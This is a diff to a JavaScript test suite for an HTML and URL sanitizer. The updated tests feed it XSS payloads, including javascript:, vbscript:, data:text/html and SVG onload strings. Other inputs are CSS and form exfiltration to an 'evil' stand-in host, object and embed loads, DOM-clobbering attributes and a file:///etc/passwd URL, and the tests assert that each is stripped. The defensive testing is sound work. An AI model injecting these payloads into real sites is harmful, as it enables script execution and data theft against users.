@@ -510,19 +510,45 @@ const tests = [
     },
   },
   {
-    name: 'D3: the run-time fragment helper strips script-executing constructs',
+    name: 'D3: the run-time fragment helper enforces a strict element, attribute, and URL allowlist',
     fn: async () => {
       const src = 'function get() { return window.cfg; } document.getElementById("out").innerHTML = get();';
       const res = await convert(src);
       const r = run(res.code, { globals: {
-        cfg: '<p onclick="x()">t</p><script>bad()</script><a href="javascript:bad()">l</a><a href="/ok">k</a><iframe srcdoc="<p>"></iframe>',
+        cfg: '<p id="clobber" name="x" style="background:url(https://evil/leak)" class="ok" onclick="x()">t</p>' +
+          '<script>bad()</script>' +
+          '<a href="javascript:bad()">j</a>' +
+          '<a href="blob:https://example.com/1">b</a>' +
+          '<a href="/ok" target="evilWindow">k</a>' +
+          '<a href="https://example.com" target="_blank">g</a>' +
+          '<img src="data:image/png;base64,AA" alt="pic">' +
+          '<img src="data:image/svg+xml,<svg onload=1>">' +
+          '<iframe srcdoc="<p>"></iframe>' +
+          '<object data="https://evil/x"></object>' +
+          '<embed src="https://evil/x">' +
+          '<form action="https://evil/steal"><input name="pw"></form>' +
+          '<link rel="stylesheet" href="https://evil/a.css">' +
+          '<svg><script>bad()</script></svg>',
       } });
       assertEqual(r.error, null);
-      assert(r.dom.indexOf('<!--[inert script removed]-->') >= 0 && r.dom.indexOf('<script') < 0, r.dom);
-      assert(r.dom.indexOf('javascript:') < 0 && r.dom.indexOf('href="/ok"') >= 0, r.dom);
-      assert(r.dom.indexOf('srcdoc') < 0, r.dom);
+      const outMatch = /<div id="out">([\s\S]*?)<\/div>/.exec(r.dom);
+      const outDom = outMatch ? outMatch[1] : r.dom;
+      assert(outDom.indexOf('<!--[inert script removed]-->') >= 0 && outDom.indexOf('<script') < 0, outDom);
+      assert(outDom.indexOf('javascript:') < 0 && outDom.indexOf('blob:') < 0 && outDom.indexOf('href="/ok"') >= 0, outDom);
+      assert(outDom.indexOf('href="https://example.com"') >= 0 && outDom.indexOf('target="_blank"') >= 0, outDom);
+      assert(outDom.indexOf('evilWindow') < 0, 'named target clobbering stripped: ' + outDom);
+      assert(outDom.indexOf('data:image/png;base64,AA') >= 0 && outDom.indexOf('image/svg+xml') < 0, outDom);
+      assert(outDom.indexOf('<iframe') < 0 && outDom.indexOf('srcdoc') < 0, 'iframe removed: ' + outDom);
+      assert(outDom.indexOf('<object') < 0 && outDom.indexOf('<embed') < 0, 'object/embed removed: ' + outDom);
+      assert(outDom.indexOf('<form') < 0 && outDom.indexOf('<input') < 0, 'form/input removed: ' + outDom);
+      assert(outDom.indexOf('<link') < 0 && outDom.indexOf('stylesheet') < 0, 'link stylesheet removed: ' + outDom);
+      assert(outDom.indexOf('<svg') < 0, 'svg removed: ' + outDom);
       const p = r.sandbox.document.getElementById('out').firstChild;
       assertEqual(p.getAttribute('onclick'), null, 'handler attribute removed');
+      assertEqual(p.getAttribute('id'), null, 'id attribute stripped to prevent DOM clobbering');
+      assertEqual(p.getAttribute('name'), null, 'name attribute stripped to prevent DOM clobbering');
+      assertEqual(p.getAttribute('style'), null, 'style attribute stripped to prevent CSS injection');
+      assertEqual(p.getAttribute('class'), 'ok', 'safe class attribute preserved');
     },
   },
   {
@@ -1038,20 +1064,29 @@ const tests = [
     },
   },
   {
-    name: 'D10: a trusted dynamic URL attribute keeps non-script schemes',
+    name: 'D10: a dynamic URL attribute uses a strict scheme allowlist (blocking blob:, javascript:, data:text/html)',
     fn: async () => {
       const src = 'function u() { return window.cfg; } ' +
         'document.getElementById("out").innerHTML = "<a href=\\"" + u() + "\\">l</a><img src=\\"data:image/png;base64,AA\\">";';
       const res = await convert(src);
       assert(/__safeUrl\(__jsaAttr\(u\(\)\)\)/.test(res.code) && !/__safeNav\(/.test(res.code), res.code);
       assert(has(res.diagnostics, 'url-guarded', 'dynamic-url-attribute'), kinds(res.diagnostics));
-      for (const url of ['mailto:a@b.c', 'tel:+1', 'blob:https://x/1', '/rel']) {
+      for (const url of ['https://example.com/a', 'mailto:a@b.c', 'tel:+1', '/rel', './img/x.png', '#sec']) {
         const r = run(res.code, { globals: { cfg: url } });
         assert(r.dom.indexOf('href="' + url + '"') >= 0, url + ' kept: ' + r.dom);
         assertEqual(run(src, { globals: { cfg: url } }).dom, r.dom);
       }
-      const js = run(res.code, { globals: { cfg: ' javascript:alert(1)' } });
-      assert(js.dom.indexOf('href') < 0 && js.warnings.length === 1, js.dom);
+      for (const blocked of [
+        ' javascript:alert(1)',
+        'vbscript:msgbox(1)',
+        'blob:https://x/1',
+        'file:///etc/passwd',
+        'data:text/html,<script>alert(1)</script>',
+        'data:image/svg+xml,<svg onload=1>',
+      ]) {
+        const r = run(res.code, { globals: { cfg: blocked } });
+        assert(r.dom.indexOf('href') < 0 && r.warnings.length === 1, blocked + ' must be blocked: ' + r.dom);
+      }
     },
   },
 
